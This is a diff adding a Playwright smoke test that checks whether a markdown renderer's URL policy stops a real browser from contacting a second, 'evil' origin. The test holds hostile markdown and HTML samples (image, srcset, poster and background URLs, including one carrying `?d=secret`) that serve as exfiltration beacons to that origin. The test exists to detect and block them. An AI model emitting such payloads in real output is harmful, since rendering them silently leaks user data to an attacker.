@@ -1,0 +1,141 @@
+/**
+ * Playwright smoke for `createUrlPolicy`: does a real browser really send nothing?
+ *
+ * The unit tests check the markup. Only a browser can show that no request left
+ * before the markup was rewritten, so this serves the built package from one
+ * origin, streams hostile markdown through the real worker, and counts what
+ * arrives at a second origin. Each case also runs WITHOUT the policy and must be
+ * caught fetching, so a silent run cannot pass by testing nothing.
+ *
+ * Run after `node packages/brookmd/scripts/build.mjs`:
+ *
+ *     node web/url-policy.smoke.mjs
+ */
+import { chromium } from "playwright";
+import assert from "node:assert/strict";
+import { existsSync, readdirSync, readFileSync } from "node:fs";
+import { createServer } from "node:http";
+import { homedir } from "node:os";
+import path from "node:path";
+import { fileURLToPath } from "node:url";
+
+const DIST = path.resolve(path.dirname(fileURLToPath(import.meta.url)), "../packages/brookmd/dist");
+const MIME = { ".js": "text/javascript", ".wasm": "application/wasm", ".html": "text/html" };
+
+/** Playwright's own browser, or any chromium already in its cache. */
+function chromiumPath() {
+  if (existsSync(chromium.executablePath())) return undefined;
+  const cache = path.join(homedir(), ".cache", "ms-playwright");
+  for (const dir of existsSync(cache) ? readdirSync(cache).sort().reverse() : []) {
+    for (const bin of ["chrome-linux/chrome", "chrome-linux64/chrome", "chrome-linux/headless_shell", "chrome-headless-shell-linux64/chrome-headless-shell"]) {
+      if (dir.startsWith("chromium") && existsSync(path.join(cache, dir, bin))) return path.join(cache, dir, bin);
+    }
+  }
+  throw new Error("no chromium found; run `npx playwright install chromium`");
+}
+
+const listen = (handler) =>
+  new Promise((resolve) => {
+    const server = createServer(handler).listen(0, "127.0.0.1", () =>
+      resolve({ server, origin: `http://127.0.0.1:${server.address().port}` }),
+    );
+  });
+
+const app = await listen((req, res) => {
+  const { pathname } = new URL(req.url, "http://x");
+  if (pathname === "/") return res.writeHead(200, { "content-type": "text/html" }).end("<!doctype html><body>");
+  const file = path.join(DIST, path.normalize(pathname));
+  if (!file.startsWith(DIST + path.sep) || !existsSync(file)) return res.writeHead(404).end();
+  res.writeHead(200, { "content-type": MIME[path.extname(file)] ?? "text/plain" }).end(readFileSync(file));
+});
+let leaked = [];
+const evil = await listen((req, res) => {
+  leaked.push(req.url);
+  res.writeHead(204).end();
+});
+const E = evil.origin;
+
+const CASES = {
+  "markdown image": `Chart: ![chart](${E}/q?d=secret) and more text.\n`,
+  "reference image": `[c]: ${E}/ref\n\nChart: ![chart][c]\n`,
+  "img srcset": `Look <img src="/own.png" srcset="${E}/s1 1x, ${E}/s2 2x" alt="i"> here.\n`,
+  "source srcset": `Look <picture><source srcset="${E}/src"><img src="/own.png" alt="i"></picture> here.\n`,
+  "video poster": `Look <video poster="${E}/poster"></video> here.\n`,
+  "table background": `<table background="${E}/bg"><tr><td>cell</td></tr></table>\n\ntext\n`,
+  "list item": `- one ![a](${E}/li1)\n- two ![b](${E}/li2)\n- three\n`,
+  "table cell": `| a | b |\n|---|---|\n| ![a](${E}/td1) | x |\n| y | ![b](${E}/td2) |\n`,
+  "blockquote": `> one ![a](${E}/bq1)\n>\n> two ![b](${E}/bq2)\n`,
+  "string override": `<think>\nHm ![a](${E}/think)\n</think>\n\ntext\n`,
+  "element override": `<ponder>\nHm ![a](${E}/ponder)\n</ponder>\n\ntext\n`,
+};
+
+const browser = await chromium.launch({ executablePath: chromiumPath() });
+try {
+  const page = await browser.newPage();
+  await page.goto(app.origin);
+
+  /** Stream `markdown` in small chunks, sampling requests mid-stream and after. */
+  async function run(markdown, withPolicy) {
+    // The sanitizer always drops <source> and <video>, so only an app that turned
+    // it off can have them. The policy has to hold there too.
+    const unsafeHtml = /<(source|video)/.test(markdown);
+    leaked = [];
+    await page.evaluate(
+      async ({ markdown, withPolicy, unsafeHtml }) => {
+        const [{ BrookClient }, { mountBrookMarkdown, createUrlPolicy }] = await Promise.all([
+          import("/client.js"),
+          import("/dom.js"),
+        ]);
+        const client = new BrookClient({
+          config: { ...(unsafeHtml ? { unsafeHtml } : { htmlAllowlist: [] }), blockHtml: true, blockData: true, componentTags: ["think", "ponder"] },
+        });
+        const host = document.body.appendChild(document.createElement("div"));
+        const mount = mountBrookMarkdown(client, host, {
+          urlTransform: withPolicy ? createUrlPolicy() : undefined,
+          components: {
+            think: (p) => `<aside>${p.html}</aside>`,
+            ponder: (p) => {
+              const el = document.createElement("aside");
+              el.innerHTML = p.html;
+              return el;
+            },
+          },
+        });
+        const frame = () => new Promise((r) => requestAnimationFrame(() => setTimeout(r, 0)));
+        for (let i = 0; i < markdown.length; i += 7) {
+          client.append(markdown.slice(i, i + 7));
+          await frame();
+        }
+        window.__finish = async () => {
+          client.finalize();
+          for (let i = 0; i < 200 && (client.getSnapshot().length === 0 || client.getSnapshot().some((b) => b.open)); i++) await frame();
+          const html = host.innerHTML;
+          await new Promise((r) => setTimeout(r, 100));
+          mount.destroy();
+          client.destroy();
+          host.remove();
+          return html;
+        };
+      },
+      { markdown, withPolicy, unsafeHtml },
+    );
+    await page.waitForTimeout(100);
+    const midStream = leaked.length;
+    const html = await page.evaluate(() => window.__finish());
+    await page.waitForTimeout(100);
+    return { midStream, total: leaked.length, html };
+  }
+
+  for (const [name, markdown] of Object.entries(CASES)) {
+    const control = await run(markdown, false);
+    assert.ok(control.total > 0, `${name}: the control made no request, so this case proves nothing\n${control.html}`);
+    const guarded = await run(markdown, true);
+    assert.deepEqual(leaked, [], `${name}: ${guarded.midStream} request(s) mid-stream, ${guarded.total} in all`);
+    assert.ok(!guarded.html.includes(E), `${name}: the blocked origin is still in the page\n${guarded.html}`);
+    console.log(`ok  - ${name} (control: ${control.total} request(s), with policy: 0)`);
+  }
+} finally {
+  await browser.close();
+  app.server.close();
+  evil.server.close();
+}
